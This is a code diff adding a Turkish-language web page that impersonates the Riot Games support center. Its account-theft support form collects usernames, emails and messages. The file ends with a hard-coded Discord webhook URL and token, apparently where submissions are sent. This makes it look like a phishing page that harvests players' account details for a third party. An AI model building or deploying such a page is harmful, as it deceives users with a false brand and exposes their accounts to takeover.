@@ -1,0 +1,50 @@
+<title>Riot Games - Destek Merkezi</title>
+<div class="riot-logo">Riot Games</div>
+<div class="riot-subtitle">Destek Merkezi</div>
+<h1 class="page-title">Hesap Güvenliği Destek</h1>
+<p class="page-description">
+                Hesabınızla ilgili güvenlik sorunları için bizimle iletişime geçin.<br>
+                Destek ekibimiz en kısa sürede size yardımcı olacaktır.
+            </p>
+<form class="support-form" id="supportForm">
+                <div class="form-row">
+                    <div class="form-group">
+                        <label class="form-label" for="username">Kullanıcı Adı</label>
+                        <input type="text" id="username" name="username" class="form-input" required="">
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label" for="email">E-posta Adresi</label>
+                        <input type="email" id="email" name="email" class="form-input" required="">
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label class="form-label" for="subject">Konu</label>
+                    <select id="subject" name="subject" class="form-select" required="">
+                        <option value="">Konu seçiniz</option>
+                        <option value="Hesap Çalınma">Hesap Çalınma</option>
+                    </select>
+                </div>
+                
+                <div class="form-group">
+                    <label class="form-label" for="priority">Öncelik</label>
+                    <select id="priority" name="priority" class="form-select" required="">
+                        <option value="">Öncelik seçiniz</option>
+                        <option value="Yüksek">Yüksek - Acil</option>
+                        <option value="Orta">Orta - Normal</option>
+                        <option value="Düşük">Düşük - Genel Soru</option>
+                    </select>
+                </div>
+                
+                <div class="form-group">
+                    <label class="form-label" for="message">Mesajınız</label>
+                    <textarea id="message" name="message" class="form-textarea" placeholder="Sorununuzu detaylı bir şekilde açıklayın..." required=""></textarea>
+                </div>
+                
+                <div class="submit-section">
+                    <button type="submit" class="submit-button" id="submitBtn">
+                        Destek Talebi Gönder
+                    </button>
+                </div>
+            </form>
+const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1386236446184312944/7Yueq0VRUfzAShBjqWnZDXBRu_DTwrnUJAYw8AHsH2aoSr3UEYg0y9fVWkmk6pQqBcLL';
